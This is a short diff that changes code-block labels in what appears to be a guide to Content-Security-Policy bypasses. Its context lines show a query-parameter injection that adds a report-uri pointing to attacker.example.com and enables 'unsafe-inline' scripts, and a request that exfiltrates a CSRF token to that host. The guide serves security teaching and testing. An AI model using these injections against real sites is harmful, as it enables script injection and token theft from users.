@@ -38,14 +38,14 @@ curl -si "https://target.example.com/?param=test%3Btest" | grep -i content-secur
 
 ### Step 3 — Inject New Directive
 
-```
+```http
 GET /?parameter=https://attacker.example.com/report;script-src-elem 'unsafe-inline' HTTP/1.1
 Host: target.example.com
 ```
 
 Resulting CSP:
 
-```
+```text
 Content-Security-Policy: ...; report-uri https://attacker.example.com/report;script-src-elem 'unsafe-inline'
 ```
 
@@ -78,7 +78,7 @@ enforcement in Chrome. **Scope:** Chrome-specific.
 
 ### Step 3 — Capture Exfiltrated Data
 
-```
+```http
 GET /log?data=%0A<input+type="hidden"+name="csrf"+value="AbCdEf1234" HTTP/1.1
 Host: attacker.example.com
 ```
@@ -143,7 +143,7 @@ server.
 
 ## Nonce- and Hash-Based CSP
 
-```
+```text
 Content-Security-Policy: script-src 'nonce-r4nd0mV4lu3'
 <script nonce="r4nd0mV4lu3">...</script>
 ```
@@ -166,7 +166,7 @@ Content-Security-Policy: script-src 'nonce-r4nd0mV4lu3'
 **`ALLOW-FROM` silently ignored** by modern browsers. Pages relying on it have
 **no effective framing restriction**.
 
-```
+```text
 frame-ancestors 'none'
 frame-ancestors 'self'
 frame-ancestors 'self' https://trusted.com https://*.partner.com
